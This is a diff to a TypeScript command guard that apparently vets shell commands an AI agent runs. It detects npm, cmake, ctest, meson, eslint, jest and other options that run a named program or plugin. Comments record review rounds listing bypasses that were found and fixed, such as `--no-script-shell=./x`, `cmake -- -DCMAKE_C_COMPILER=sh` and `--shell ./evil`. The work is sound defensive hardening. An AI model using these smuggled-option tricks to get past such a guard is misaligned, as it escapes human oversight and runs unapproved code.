   if (manager === "uv" && sub === "run" && managerArgs.some((a) => /^--with(-requirements|-editable)?(=|$)/.test(a))) return "uv run --with installs packages, which runs their install scripts";
-  if (manager !== "pip" && manager !== "pip3" && manager !== "uv" && manager !== "cargo" && manager !== "go" && manager !== "gem" && sub === "audit" && managerArgs.includes("fix")) return `${manager} audit fix installs packages, which runs their install scripts`;
+  if (manager !== "pip" && manager !== "pip3" && manager !== "uv" && manager !== "cargo" && manager !== "go" && manager !== "gem" && sub === "audit" && managerArgs.some((a) => a === "fix" || /^--?f/i.test(a) || /^--f/.test(npmFolded(a)))) return `${manager} audit fix installs packages, which runs their install scripts`;
   if (manager === "yarn" && !sub) return "yarn without a subcommand installs packages";
   if (manager === "go" && sub === "run" && managerArgs.some((a) => a.includes("@"))) return "go run of a remote package downloads and runs it";
   // (Project review 6, Opus, Sol, Neon: `go env -w` / `-u` writes Go's own settings file, outside
@@ -4129,7 +4303,7 @@ const TOX_OPTIONS: Getopt = {
   values: "cefmpx",
   long: {
     conf: "value", env: "value", factor: "value", labels: "value",
-    override: "value", parallel: "optional", "work-dir": "value",
+    override: "value", parallel: "optional", "workdir": "value",
     root: "value", "result-json": "value", color: "value",
     help: "flag", version: "flag", verbose: "flag", quiet: "flag",
     recreate: "flag", "list-envs": "flag", "skip-missing-interpreters": "optional",
@@ -4156,6 +4330,14 @@ export interface CodeFile {
   implicit?: boolean;
 }
 const expands = (w: string) => /[$`*?[\]]/.test(w) || /^~[^/]/.test(w);
+const CODE_FILE_OPTIONS: Record<string, [string, string][]> = {
+  nox: [["f", "--noxfile"]],
+  eslint: [["c", "--config"], ["f", "--format"], ["", "--parser"]],
+  prettier: [["", "--config"], ["", "--plugin"]],
+  markdownlint: [["c", "--config"], ["r", "--rules"]],
+  "markdownlint-cli2": [["", "--config"]],
+  "cargo-nextest": [["", "--config-file"], ["", "--tool-config-file"]],
+};
 export function codeFiles(name: string, args: string[], cwd: string | undefined): CodeFile[] {
   if (MAKES.has(name)) {
     const { files, dirs } = makeFiles(args);
@@ -4207,6 +4389,13 @@ export function codeFiles(name: string, args: string[], cwd: string | undefined)
     return valued(args, "c", "--conf").map((v) => ({ word: v.startsWith("=") ? v.slice(1) : v, dir: cwd }));
   }
   if (name === "sed" || AWKS.has(name)) return valued(args, "f", "--file").map((word) => ({ word, dir: cwd }));
+  // (Project review 7, round 88, Opus: a config or plugin file these tools import or run, `nox -f`,
+  // `eslint -c e.mjs`, `prettier --plugin=p.mjs`, `markdownlint -r r.js`, nextest's config, is read
+  // for a change time as make's `-f` is.)
+  // (Round 89, Sol, Opus: past cargo's global options or a `+toolchain` too.)
+  const options = name === "cargo" && args.includes("nextest") ? CODE_FILE_OPTIONS["cargo-nextest"] : CODE_FILE_OPTIONS[name];
+  // (eslint's `-f json` is a formatter by name; a path, with a `/` or a leading `.`, is a file.)
+  if (options) return options.flatMap(([short, long]) => (short ? valued(args, short, long) : valued(args, "\u0000", long)).filter((w) => !(name === "eslint" && (long === "--format" || long === "--parser") && !/^\.|\//.test(w)))).flatMap((w) => (w.startsWith("=") ? [w, w.slice(1)] : [w])).map((word) => ({ word, dir: cwd }));
   if (SHELLS.has(name)) {
     const script = shellScript(name, args);
     return script === undefined ? [] : [{ word: script, dir: cwd }];
@@ -4377,6 +4566,15 @@ function makeProblem(args: string[], cwd: string | undefined, inProject: ((p: st
 // does: npm's `--script-shell`, `--node-options`, `--userconfig`, `--globalconfig`, pnpm's
 // `--config.<key>`; cargo's `--config` (`build.rustc-wrapper=...`); go's `-toolexec`, `-exec`
 // and `-vettool`. Words after `--` (and go's `-args`) go to the program, not the manager.
+// How npm's option reader (nopt) reads a long word: any number of dashes, any case, `_` for `-`, and
+// any number of `no-` stripped (the value kept). Other words are returned as they are.
+const npmFolded = (a: string) => {
+  if (!a.startsWith("--")) return a;
+  const eq = a.indexOf("=");
+  let n = (eq < 0 ? a : a.slice(0, eq)).toLowerCase().replace(/_/g, "-").replace(/^-+/, "");
+  while (n.startsWith("no-")) n = n.slice(3);
+  return "--" + n + (eq < 0 ? "" : a.slice(eq));
+};
 const PM_PROGRAM_OPTIONS = ["--script-shell", "--node-options", "--userconfig", "--globalconfig", "--init-module"];
 // The words of the npm family after which managerProblem reads a script or a package by name.
 const NPM_FAMILY = ["npm", "pnpm", "yarn", "bun"];
@@ -4384,9 +4582,17 @@ const NPM_RUN = ["run", "run-script", "rum", "urn"];
 const NPM_SPEC = ["pack", "view", "info", "show", "v"];
 function managerProblem(name: string, args: string[]): string | undefined {
   const end = args.findIndex((a) => a === "--" || (name === "go" && /^--?args$/.test(a)));
-  const own = end < 0 ? args : args.slice(0, end);
+  // (Project review 7, round 37, Neon: go's flag reading takes the word after a flag with no `=`
+  // as its value, `go test -run -args -exec sh`: after an option word, every word is read.)
+  const own = end < 0 || (name === "go" && end > 0 && /^-[^=]*$/.test(args[end - 1])) ? args : args.slice(0, end);
   if (NPM_FAMILY.includes(name)) {
-    const option = own.find((a) => abbreviates(a, PM_PROGRAM_OPTIONS) || /^--(script|node|init)_/.test(a) || /^--config\./.test(a));
+    // (Project review 7, round 136, Sol: npm's option reader strips any number of `no-` and still
+    // takes the value, `--no-script-shell=./x`; Opus: npm hands a CLI key on to the scripts it runs
+    // as `npm_config_<key lowercased, _ for ->`, which a nested npm reads, `--Script-Shell=./x`.
+    // Each long word is read with its dashes, case, `_` and `no-` prefixes folded. Short options
+    // (`-s`) stay as they are; single-dash long words ask above.)
+    const folded = npmFolded;
+    const option = own.find((a) => abbreviates(a, PM_PROGRAM_OPTIONS) || abbreviates(folded(a), PM_PROGRAM_OPTIONS) || /^--(script|node|init)_/i.test(a) || /^--config\./.test(folded(a)));
     if (option) return `${name} ${option.split("=")[0]} picks the program scripts run with, or a config that does`;
     // (Council project review 2, round 2, Mythos: npm supplies an `env` script of its own where
     // package.json has none, which prints the environment or runs the words after it.)
@@ -4465,10 +4671,17 @@ function managerProblem(name: string, args: string[]): string | undefined {
 // Council project review 2 (Mythos): what a compiler or build tool the rules allow by name runs
 // beyond the project's own build, read from its words. Python tools (argparse) take any unique
 // prefix of a long option.
+// cmake variables whose value names no program, file or flags (project review 7).
+const CMAKE_PLAIN_D = /^-D(CMAKE_BUILD_TYPE|BUILD_SHARED_LIBS|BUILD_TESTING|CMAKE_EXPORT_COMPILE_COMMANDS|CMAKE_VERBOSE_MAKEFILE|CMAKE_COLOR_DIAGNOSTICS)(:(STRING|BOOL))?$/;
 const CMAKE_SAFE = /^CMAKE_(BUILD_TYPE|INSTALL_PREFIX|EXPORT_COMPILE_COMMANDS|(C|CXX|CUDA|OBJC|OBJCXX|HIP)_(STANDARD|STANDARD_REQUIRED|EXTENSIONS)|POSITION_INDEPENDENT_CODE|VERBOSE_MAKEFILE|COLOR_DIAGNOSTICS|COLOR_MAKEFILE|INTERPROCEDURAL_OPTIMIZATION|UNITY_BUILD|MESSAGE_LOG_LEVEL|FIND_DEBUG_MODE|SKIP_RPATH|SKIP_INSTALL_RPATH|BUILD_WITH_INSTALL_RPATH|OSX_ARCHITECTURES|OSX_DEPLOYMENT_TARGET|(RUNTIME|LIBRARY|ARCHIVE)_OUTPUT_DIRECTORY|EXPORT_PACKAGE_REGISTRY|FIND_PACKAGE_PREFER_CONFIG|DISABLE_PRECOMPILE_HEADERS|SUPPRESS_REGENERATION|WARN_DEPRECATED|ERROR_DEPRECATED|INSTALL_MESSAGE|BUILD_PARALLEL_LEVEL)$/;
 const RUSTUP_PROXIES = new Set(["rustc", "rustfmt", "rustdoc", "cargo", "cargo-clippy", "clippy-driver", "cargo-fmt", "rust-gdb", "rust-gdbgui", "rust-lldb", "rust-analyzer", "rls", "cargo-miri"]);
 function buildToolProblem(name: string, args: string[], cwd?: string): string | undefined {
-  const own = args.slice(0, args.includes("--") ? args.indexOf("--") : args.length);
+  // (Project review 7, from the review 5 closing round, Mythos: a `--` right after an option
+  // that may take a value is that value, `ctest -R -- -S x.cmake`, `just --dotenv-path --
+  // --shell ./evil`: the tool's own options go on past it, so every word is read.)
+  const cut = args.indexOf("--");
+  const own = cut < 0 || (cut > 0 && /^-[^=]*$/.test(args[cut - 1])) ? args : args.slice(0, cut);
+  const ownWords = own;
   const operands = own.filter((a) => !a.startsWith("-"));
   // (Council project review 2, round 35, Mythos: an `@file` of options, or clang's `--config`,
   // read from standard input, a descriptor, a device or a process substitution holds options the
@@ -4506,7 +4719,7 @@ function buildToolProblem(name: string, args: string[], cwd?: string): string | 
       return words.some((w) => !plainOption.test(w)) || !!buildToolProblem(name, words);
     });
     if (again) return `${name} -fcompare-debug= with an option that runs a program or loads a plugin`;
-    const word = args.find((a, i) => /^(-wrapper|-load|-B.*|--prefix(=.*)?|-fmodule-mapper(=.*)?|-fplugin(=.*|-arg.*)?|-fpass-plugin=.*|--?specs(=.*)?|--ld-path(=.*)?|-Xclang|-ccc-.*|--gcc-toolchain(=.*)?|--gcc-install-dir(=.*)?)$/.test(a) || (/^-fuse-ld=/.test(a) && a.includes("/")) || (/^(-Wl,|-Wp,|--for-linker=)/.test(a) && /plugin/.test(a)) || ((a === "-Xlinker" || a === "--for-linker") && /plugin/.test(args[i + 1] ?? "")));
+    const word = args.find((a, i) => /^(-wrapper|-load|-B.*|--prefix(=.*)?|-fmodule-mapper(=.*)?|-fplugin(=.*|-arg.*)?|-fpass-plugin=.*|--?specs(=.*)?|--ld-path(=.*)?|-Xclang|-ccc-.*|--?gcc-toolchain(=.*)?|--?gcc-install-dir(=.*)?)$/.test(a) || (/^-fuse-ld=/.test(a) && a.includes("/")) || (/^(-Wl,|-Wp,|--for-linker=)/.test(a) && /plugin/.test(a)) || ((a === "-Xlinker" || a === "--for-linker") && /plugin/.test(args[i + 1] ?? "")));
     if (word) return `${name} ${word.split("=")[0]} runs a program or loads a plugin the call names`;
   }
   if (name === "rustc") {
@@ -4524,6 +4737,14 @@ function buildToolProblem(name: string, args: string[], cwd?: string): string | 
     if (args.some((a) => /^(-[a-zA-Z]*o|--set-config)/.test(a))) return "ccache -o sets ccache's config, which can name a program to run (compiler, prefix_command)";
   }
   if (name === "cmake") {
+    // (Project review 7, round 35, Neon: outside `cmake --build` (its first word) and script
+    // mode, cmake ignores a `--` and reads the options after it, `cmake -B b -- -DCMAKE_C_COMPILER=sh`.)
+    const own = args[0] === "--build" ? ownWords : args;
+    // (Round 88, Sol: CMake's parser splits an option word at a space, `'--target -fx'`,
+    // `'--install x'`: one with a space asks, but a -D value or a -G generator name.)
+    // (Round 89, Opus: `'-D CMAKE_TOOLCHAIN_FILE=x'`, a space right after the D, is no -D the reader reads.)
+    const spaced = own.find((a) => /^-.*\s/s.test(a) && !/^-D\S/.test(a) && !/^-G/.test(a));
+    if (spaced) return `cmake ${spaced.split(/\s/)[0]}: an option word with a space, which cmake reads as the option and its value`;
     const word = own.find((a) => /^-[EPC]/.test(a) || /^--toolchain(=|$)/.test(a));
     if (word) return `cmake ${word.slice(0, 2)} runs a command or a script the call names`;
     // (Round 2, Opus: a compiler, launcher or toolchain file named on the command line is run.)
@@ -4546,13 +4767,38 @@ function buildToolProblem(name: string, args: string[], cwd?: string): string | 
     if (set) return "cmake -D sets a CMake variable outside a short list of harmless ones: many name a program, a script or compiler options the build runs";
     // `cmake --build <dir> -- <words>` hands the words to the build tool, make or ninja.
     // (Round 5: read from an allowlist, as make's file and directory checks need a place.)
+    // (Project review 7, round 86, Sol: `--target` values are handed to the build tool too,
+    // `--target SHELL=./sh`, `--target=-f../x.mk`, `-t 'a;b'`: one that is not a plain target name
+    // asks.)
+    if (own.includes("--build")) {
+      const before = args.includes("--") ? args.slice(0, args.indexOf("--")) : args;
+      const bad = (v: string | undefined) => v === undefined || v === "" || /^-|[=;\s$`'"\\]/.test(v);
+      for (let i = 0; i < before.length; i++) {
+        const a = before[i];
+        // (Round 87, Sol: cmake splits `'--target -fx'` at its space too.)
+        const attached = /^(--target[=\s]|-t)(.+)$/s.exec(a);
+        if (attached && a !== "-t" && bad(attached[2])) return `cmake --build ${a.split("=")[0]}: a target the build tool may read as an option or a variable`;
+        if (a === "--target" || a === "-t") {
+          if (bad(before[i + 1])) return `cmake --build ${a}: a target the build tool may read as an option or a variable`;
+          for (let j = i + 1; j < before.length && !before[j].startsWith("-"); j++) if (bad(before[j])) return `cmake --build ${a}: a target the build tool may read as an option or a variable`;
+        }
+      }
+    }
     if (own.includes("--build") && args.includes("--")) {
       const word = args.slice(args.indexOf("--") + 1).find((w) => !/^(-j\d*|-l\d*|\d+|-k|-v|-n|--keep-going|--dry-run|-s|--silent|VERBOSE=\d)$/.test(w));
       if (word !== undefined) return `cmake --build -- ${word}: words for the build tool outside a short list (-j, -k, -v), which may name a makefile or a variable`;
     }
   }
   if (name === "ctest") {
-    const word = own.find((a) => /^(-S.*|--script|--script-new-process|--build-and-test|--test-command)(=.*)?$/.test(a));
+    // (Round 37, Neon: `ctest -- -S x.cmake`: every word is read. Round 38, Opus: `--overwrite`
+    // replaces a dashboard command (`BuildCommand=`), and a dashboard run (-T, -D, -M) runs the
+    // configured ones and may submit: they ask too. Round 40, Opus: `--launch -- cmd` and
+    // `--instrument -- cmd` run the command after `--`.)
+    // (Project review 7, round 88, Sol: `--script-run` runs a script as -S does, and CMake's
+    // parser splits an option word at a space, `'--script x.cmake'`: an option word with one asks.)
+    const spaced = args.find((a) => /^-.*\s/s.test(a));
+    if (spaced) return `ctest ${spaced.split(/\s/)[0]}: an option word with a space, which ctest reads as the option and its value`;
+    const word = args.find((a) => /^(-S.*|--script|--script-new-process|--script-run|--build-and-test|--test-command|--overwrite|--launch|--instrument|-T.*|--test-action|-D.*|--dashboard|-M.*|--test-model|--extra-submit)(=.*)?$/.test(a));
     if (word) return `ctest ${word} runs a script or a command the call names`;
   }
   if (name === "just") {
@@ -4565,11 +4811,37 @@ function buildToolProblem(name: string, args: string[], cwd?: string): string | 
     if (sub) return `tox ${sub} runs a command the call names`;
     const word = own.find((a) => (/^-[a-zA-Z]*x/.test(a) && !a.startsWith("--")) || abbreviates(a, ["--override"]));
     if (word) return `tox ${word.split("=")[0]} overrides tox's config, the commands it runs among it`;
+    // (Round 90-91, Opus: `--discover ./py`, `--discover py`: rules.ts tempPython reads every value.)
   }
   if (name === "meson") {
     if (operands[0] === "devenv") return "meson devenv runs a command the call names";
     const word = own.find((a) => abbreviates(a, ["--wrapper", "--gdb-path"]));
     if (word) return `meson ${word.split("=")[0]} runs a program the call names`;
+    // (Project review 7, round 86, Opus: meson takes a prefix of `--ninja-args`, `--ninja-a=-f,x`;
+    // and `-Dc_args=-fplugin=./x.so`, `-Dc_link_args=`, hands the compiler options as gcc's or
+    // cmake's FLAGS do.)
+    const passed = own.find((a) => abbreviates(a, ["--ninja-args", "--vs-args", "--xcode-args"]));
+    if (passed) return `meson ${passed.split("=")[0]} hands its build tool arguments the rules do not read`;
+    const flags = own.find((a, i) => /^[\w.:-]*_args(=|$)/.test(a === "-D" ? (own[i + 1] ?? "") : a.startsWith("-D") ? a.slice(2) : a.startsWith("--") ? a.slice(2) : ""));
+    if (flags) return `meson ${flags.split("=")[0]} hands the compiler or linker options the call names`;
+  }
+  // (Project review 7, round 89, Opus: `eslint --init`, `--inspect-config`, `vitest init` and
+  // `golangci-lint custom` download and run packages; pyright's `--pythonpath` runs the interpreter
+  // it names, as mypy's `--python-executable`; nox takes a prefix of `--noxfile`.)
+  if (name === "eslint") {
+    const word = own.find((a) => /^--(init|inspect-config)(=|$)/.test(a));
+    if (word) return `eslint ${word} installs or downloads packages and runs them`;
+  }
+  // (Round 90, Sol, Opus: behind an option's value too, `vitest --root . init`.)
+  if ((name === "vitest" && operands.includes("init")) || (name === "golangci-lint" && operands.includes("custom"))) return `${name} ${name === "vitest" ? "init" : "custom"} installs or builds packages it downloads`;
+  if (name === "pyright") {
+    const word = own.find((a) => /^--pythonpath(=|$)/.test(a));
+    if (word) return "pyright --pythonpath runs the interpreter the call names";
+  }
+  if (name === "nox") {
+    // (Round 90-91: nox's interpreters, every spelling and value, are read in rules.ts tempPython.)
+    const word = own.find((a) => abbreviates(a, ["--noxfile"]) && a.split("=")[0] !== "--noxfile");
+    if (word) return `nox ${word.split("=")[0]} is a shortened --noxfile, a file nox runs`;
   }
   if (name === "mypy") {
     const word = own.find((a) => abbreviates(a, ["--python-executable", "--install-types"]));
@@ -4581,7 +4853,10 @@ function buildToolProblem(name: string, args: string[], cwd?: string): string | 
     // pytest 8.2+ reads options from @FILE; argparse abbreviates checked long options;
     // -o/--override-ini can set addopts or python_* (with spaces/quotes).
     if (pArgs.some((a) => a.startsWith("@"))) return `${name} reads arguments from an @file, which the call chose`;
-    const pOwn = pArgs.slice(0, pArgs.includes("--") ? pArgs.indexOf("--") : pArgs.length);
+    // (Round 10, Neon: as `own` above, a `--` right after an option word is its value, `pytest -k
+    // -- --baset=.`.)
+    const pCut = pArgs.indexOf("--");
+    const pOwn = pCut < 0 || (pCut > 0 && /^-[^=]*$/.test(pArgs[pCut - 1])) ? pArgs : pArgs.slice(0, pCut);
     const pChecked = ["basetemp", "pdb", "trace", "config-file", "override-ini", "rootdir", "confcutdir", "junitxml", "pyargs"];
     const abbrev = pOwn.find((a) => {
       if (!a.startsWith("--")) return false;
@@ -4614,6 +4889,12 @@ function programProblem(name: string, args: string[], cwd?: string, inProject?: 
     if (args.some((a) => /^(-e|-p|--eval|--print)(=|$)/.test(a))) return ask("bun -e/--print runs code given on the command line");
     const at = args.indexOf("run");
     if (at >= 0 && args.slice(0, at).every((a) => a.startsWith("-"))) {
+      // (Round 213, Neon: a valued option before the target takes the next word, `bun run --config
+      // bunfig.toml printenv`: an option there but a known no-value flag or an attached `--x=value` asks.)
+      const firstWord = args.findIndex((a, k) => k > at && (!a.startsWith("-") || a === "-"));
+      const BUN_FLAGS = /^(--bun|--silent|--watch|--hot|--smol|--if-present|--no-install|--no-clear-screen|--workspaces|--parallel|--sequential|--no-orphans|--verbose|-b)$/;
+      const before = args.slice(at + 1, firstWord < 0 ? args.length : firstWord).find((a) => a.startsWith("-") && !a.startsWith("--") ? a.length > 2 || !/^-b$/.test(a) : !BUN_FLAGS.test(a) && !/^--[A-Za-z][\w-]*=/.test(a));
+      if (before !== undefined) return ask(`bun run ${before}: an option before the target may take the next word as its value, so the target is not known`);
       const word = args.slice(at + 1).find((a) => !a.startsWith("-") || a === "-");
       if (word !== undefined) {
         const scripts = (() => {
@@ -5646,15 +5927,23 @@ function unnamedWrite(name: string, args: string[], filesOnly?: (sources: string
     // `--stat --apply`, `--stat --app`, `--check --no-check` apply the patch (round 4, finding 4,
     // second pass: read by git's own reading of the options).
     if (sub === "apply" && !gitApplies(call.rest)) return undefined;
-    if (sub === "stash" && ["list", "show", "create", "store"].includes(words[0] ?? "")) return undefined;
+    // (Round 50, Neon: the subcommand is the first word; with an option first it is a push, `git
+    // stash -m list`.)
+    if (sub === "stash" && ["list", "show", "create", "store"].includes(call.rest[0] ?? "")) return undefined;
     // (Council project review 1, round 3: a bare stash writes HEAD's version of each changed file,
     // and HEAD may have been moved without a write the record saw: `git symbolic-ref`.)
     if (sub === "branch" || sub === "tag") return undefined;
     // (Council project review 1, round 7: format-patch writes files whose text and suffix the
     // command chooses, `--format=%B --suffix=.test.js`, unless they go to its output.)
-    if (sub === "format-patch" && !call.rest.includes("--stdout")) return "git format-patch writes files the command shapes";
+    // (Round 50, Neon: `--stdout` only as an option of its own, before the first `--` and not after
+    // an option word that may take it as its value, `--to --stdout`.)
+    const out = call.rest.indexOf("--stdout");
+    const firstDash = call.rest.indexOf("--");
+    // (Round 51, Opus: and not turned off again, `--stdout --no-stdout`, by any prefix git takes.)
+    const toStdout = out >= 0 && (firstDash < 0 || out < firstDash) && (out === 0 || !/^-[^=]*$/.test(call.rest[out - 1]) || /^-\d+$/.test(call.rest[out - 1])) && !call.rest.some((w) => w.length >= 6 && "--no-stdout".startsWith(w.split("=")[0]));
+    if (sub === "format-patch" && !toStdout) return "git format-patch writes files the command shapes";
     // A new branch at HEAD changes no file (round 4, finding 4: the mark it would leave lasts).
-    const end = call.rest.indexOf("--");
+    const end = gitOptionsEnd(call.rest, sub);
     const own = end < 0 ? call.rest : call.rest.slice(0, end);
     const creates = sub === "checkout" ? /^-[a-zA-Z]*[bB]$/ : /^-[a-zA-Z]*[cC]$/;
     // (Round 3: `-bnb` is `-b nb`, the name attached: a word after it is a start point.)
@@ -7202,7 +7491,12 @@ export function placedReads(where: Located, scope: Scope, judgeAt: (dir: string,
       // && pwd)`.)
       // (Round 3, Opus: and inside it, a tool's place the rules find outside the project from
       // there, `(cd sub && cargo build --manifest-path up/Cargo.toml)` with up a link out.)
-      else if (v?.action === "classify" && (!(scope.root && within(p.real, scope.root)) || /outside the project/.test(v.reason))) add("classify", `${v.reason} (where it runs: ${p.real})`);
+      // (Round 233, Neon: and inside it, the decider's verdict on a tool where it runs, `(cd t/sub && uv run -p py
+      // pytest)`, `cd link && cd .. && npm test lnk2/x.js`: kept unless the call's own words are built at run time,
+      // the `x=$(cd sub && pwd)` case.)
+      // (Round 236, Neon: only for a call of nothing but assignments, `x=$(cd sub && pwd)`: a program's own
+      // `-j$(nproc)` keeps it.)
+      else if (v?.action === "classify" && (!(scope.root && within(p.real, scope.root)) || /outside the project/.test(v.reason) || !own.every((w) => /^[A-Za-z_][A-Za-z0-9_]*\+?=/.test(w)))) add("classify", `${v.reason} (where it runs: ${p.real})`);
       // Each such word as the file it names there, read or written, as the kernel walks it.
       for (const n of named) {
         if (n.here.elsewhere) continue;
@@ -7906,7 +8200,434 @@ export function argvGuard(cmd: Simple, ctx: ArgvContext): GuardVerdict | undefin
     // (B7-2: a test runner's or a builder's file operand is code it runs, `pytest x_test.py`,
     // `go run x.go`: judged by its change time too, where it names a file.)
     // (Round 6: `pytest tests/test_a.py::test_one` names the file before the `::`.)
-    if (SHELLS.has(name) || INTERPRETERS.has(name) || FILE_RUNNERS.has(name) || /^python3?(\.\d+)?$/.test(name)) for (const f of files) runs(f.includes("::") ? f.replace(/::.*$/, "") : f, FILE_RUNNERS.has(name) || f.includes("::") ? "file" : false);
+    // (Project review 7, round 93, Opus: `python -m pytest test_h.py`, `python -m unittest
+    // test_h.py` run their operands as a test runner does.)
+    const pyTest = /^python3?(\.\d+)?$/.test(name) && (isPytestCall(name, args) || args.some((a, i) => (a === "-m" && args[i + 1] === "unittest") || a === "-munittest"));
+    const jsRunner = ["vitest", "jest", "mocha"].includes(name) || (name === "bun" && args[0] === "test");
+    // (Round 93, Sol, Opus: a JS runner's module name without its extension, `--require ./h`, is
+    // `./h.js` or another Node tries; a comma list, `-r ./a.js,./h.js`, names each.)
+    const moduleRuns = (value: string) => {
+      for (const v of jsRunner ? value.split(",") : [value]) {
+        if (!v) continue;
+        runs(v, "file");
+        // (Round 94, Sol, Opus: a Python module name, `unittest test_h`, `pkg.test_h.Case`, `pytest
+        // -p h`, is its file and its packages' __init__.py at each prefix.)
+        if ((pyTest || isPytestCall(name, args)) && /^[A-Za-z_][\w.]*$/.test(v)) {
+          const parts = v.split(".");
+          for (let n = 1; n <= parts.length; n++) {
+            const stem = parts.slice(0, n).join("/");
+            runs(`${stem}.py`, "file");
+            runs(`${stem}/__init__.py`, "file");
+          }
+        }
+        // (Round 95, Sol: a bare package path, `mocha -r h/index.js`, is found in node_modules,
+        // here or in a directory above.)
+        // (Round 96, Sol, Opus: every directory up to the root, as Node walks.)
+        if (jsRunner && !/^[./]/.test(v) && !v.startsWith("node_modules/")) {
+          const depth = Math.min(64, (ctx.cwdOf?.(cmd) ?? "/").split("/").filter(Boolean).length);
+          for (let up = 0; up <= depth; up++) moduleRuns(`${"../".repeat(up)}node_modules/${v}`);
+        }
+        // (Round 94, Opus: a bare name too, `mocha -r h`, which mocha loads as ./h.js where it is.)
+        if (jsRunner && !/\.([cm]?[jt]sx?|json)$/.test(v)) for (const ext of [".js", ".mjs", ".cjs", ".ts", ".mts", ".cts", ".jsx", ".tsx", ".json", "/index.js", "/index.mjs", "/index.cjs", "/index.ts"]) runs(v + ext, "file");
+      }
+    };
+    if (SHELLS.has(name) || INTERPRETERS.has(name) || FILE_RUNNERS.has(name) || /^python3?(\.\d+)?$/.test(name)) {
+      for (const f of files) {
+        const word = f.includes("::") ? f.replace(/::.*$/, "") : f;
+        if (FILE_RUNNERS.has(name) || pyTest || jsRunner) moduleRuns(word);
+        else runs(word, f.includes("::") ? "file" : false);
+      }
+    }
+    // (Project review 7, round 95, Opus, Sol: where the runner looks a name up moves, its files are
+    // not where the check reads them: jest's `--rootDir`/`--roots`, vitest's `--root`/`-r`/`--dir`,
+    // and pytest's module names (`-p NAME`, `--pyargs`) under a PYTHONPATH or `-o pythonpath`, and
+    // every `--pyargs` name: the decider's.)
+    // (Round 96, Opus: jest reads `--root-dir` as `--rootDir`, and resolves its option files from
+    // the rootDir a `-c` config or a config above sets: a relative path in any jest option's value
+    // is the decider's.)
+    // (Round 97, Sol, Opus: `--env`, `--runner`, `--preset`, `--snapshotSerializers`, `<rootDir>/x`:
+    // every jest option's value that is a relative path or names `<rootDir>`, but those of the
+    // options that take no file.)
+    const JEST_NO_FILE = /^(testregex|testmatch|modulefileextensions|testfailureexitcode|coverageprovider|coveragereporters|collectcoveragefrom|findrelatedtests|t|testnamepattern|w|maxworkers|coverage|collectcoverage|watch|watchall|ci|bail|b|silent|verbose|i|runinband|testpathpattern|testpathignorepatterns|testpathpatterns|selectprojects|shard|detectopenhandles|forceexit|passwithnotests|updatesnapshot|u|o|onlychanged|lastcommit|listtests|clearcache|cache|colors|debug|showconfig|errorondeprecated|logheapusage|nostacktrace|notify|json|usestderr|expand|e|all|watchman|testlocationinresults|detectleaks|injectglobals|randomize|seed|changedsince|outputfile|coveragedirectory|testtimeout|maxconcurrency|workeridlememorylimit)$/;
+    // (Round 98, Opus, Sol, closed bluntly as the class circled: jest takes every word after an
+    // array option, `--setupFiles /abs/ok.js ./h.js`, a directory, `--projects p2`, and a short
+    // package name it prefixes, `--env h` (jest-environment-h): any value of an option outside the
+    // no-file list is the decider's, but jest's own names.)
+    const JEST_BUILTIN = /^(node|jsdom|happy-dom|edge-runtime|default|summary|github-actions|jest-circus|jest-jasmine2|v8|babel|text|lcov|json|html|clover|cobertura|text-summary)$/;
+    if (name === "jest" && args.some((a, i) => {
+      if (a.includes("<rootDir>")) return true;
+      const key = /^--?([A-Za-z][\w-]*)/.exec(a)?.[1]?.replace(/-/g, "").toLowerCase();
+      if (key === undefined || key.startsWith("no") && /^--no-/.test(a) || JEST_NO_FILE.test(key)) return false;
+      // (Round 127, Neon: an array option takes every word up to the next option, `--reporters
+      // default ./h.js`: each is read.)
+      // (Round 128, Sol, Opus: with `=` too, `--reporters=default ./h.js`: the words after it as well.)
+      const following = args.slice(i + 1, ((n) => (n < 0 ? args.length : i + 1 + n))(args.slice(i + 1).findIndex((w) => w.startsWith("-"))));
+      const values = a.includes("=") ? [a.slice(a.indexOf("=") + 1), ...following] : /^-[A-Za-z]./.test(a) && !a.startsWith("--") ? [a.slice(2), ...following] : following;
+      return values.some((value) => !value.startsWith("{") && !JEST_BUILTIN.test(value) && !/^(true|false|\d+%?)$/.test(value));
+    })) add({ action: "classify", reason: "jest reads its option files from its rootDir, which a config may move" });
+    // (Round 99, Sol: eslint loads a formatter named bare from node_modules, `-f h` as
+    // eslint-formatter-h; so a bare `--parser`, and prettier's bare `--plugin`: but eslint's own
+    // formatters and parser, the decider's.)
+    // (Round 100, Sol: eslint looks for eslint-formatter-<name> in node_modules before its own,
+    // `-f json` too; Opus: `--plugin h` is eslint-plugin-h, every value the decider's.)
+    const shadowed = (v: string) => {
+      let dir = ctx.cwdOf?.(cmd);
+      if (dir === undefined) return true;
+      for (let k = 0; k < 64; k++) {
+        if (fs.existsSync(path.join(dir, "node_modules", `eslint-formatter-${v}`))) return true;
+        const up = path.dirname(dir);
+        if (up === dir) break;
+        dir = up;
+      }
+      return false;
+    };
+    // (Round 101, Opus: a package this call or session writes there is read through the write
+    // record and its change time, as a runner's module is.)
+    const pkgRuns = (pkg: string) => {
+      const depth = Math.min(64, (ctx.cwdOf?.(cmd) ?? "/").split("/").filter(Boolean).length);
+      for (let up = 0; up <= depth; up++) for (const tail of ["/index.js", "/index.cjs", "/index.mjs", "/package.json", ".js"]) runs(`${"../".repeat(up)}node_modules/${pkg}${tail}`, "file");
+    };
+    // The default formatter, stylish, is looked for the same way.
+    const formats = valued(args, "f", "--format");
+    if (name === "eslint") for (const v of formats.length ? formats : ["stylish"]) if (!/^\.|\//.test(v)) pkgRuns(`eslint-formatter-${v}`);
+    // (Round 101, Opus: jest looks for jest-environment-<name> up from its rootDir before its own,
+    // `--env node`, `--env jsdom`.)
+    if (name === "jest") for (const [k, a] of args.entries()) {
+      const m = /^--(env|testEnvironment|test-environment)(=(.*))?$/.exec(a);
+      const v = m ? (m[2] ? m[3] : args[k + 1]) : undefined;
+      if (v && !/^[./]/.test(v)) pkgRuns(`jest-environment-${v}`);
+    }
+    if (name === "eslint" && ((formats.length ? formats : ["stylish"]).some((v) => !/^\.|\//.test(v) && (!/^(stylish|json|json-with-metadata|html|checkstyle|compact|jslint-xml|junit|tap|unix|visualstudio)$/.test(v) || shadowed(v))) || valued(args, "\u0000", "--plugin").length > 0)) add({ action: "classify", reason: "eslint loads a formatter or plugin package it names" });
+    // (Round 101, Sol: `--parser espree` may be a project's node_modules/espree too: every value.)
+    if (name === "eslint" && valued(args, "\u0000", "--parser").length > 0) add({ action: "classify", reason: "eslint loads a formatter or parser package it names" });
+    if (name === "prettier" && valued(args, "\u0000", "--plugin").some((v) => !/^\.|\//.test(v))) add({ action: "classify", reason: "prettier loads a plugin package it names" });
